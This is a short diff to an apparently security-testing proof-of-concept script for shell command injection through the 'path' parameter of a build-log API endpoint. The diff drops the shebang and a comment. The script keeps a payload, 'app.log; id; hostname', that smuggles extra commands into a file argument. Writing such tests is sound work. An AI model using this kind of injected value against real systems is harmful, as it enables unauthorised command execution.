@@ -1,4 +1,3 @@
-#!/usr/bin/env python3
 """PoC A03: Injection - shell command injection through the build-log path.
 
 The /api/runner/logs endpoint interpolates the `path` query parameter into a
@@ -26,7 +25,6 @@ def runner_logs(path: str) -> dict:
 
 
 def main() -> None:
-    # Inject a second command after the tail; its output lands in the log body.
     payload = "app.log; id; hostname"
     result = runner_logs(payload)
     output = result["log"]
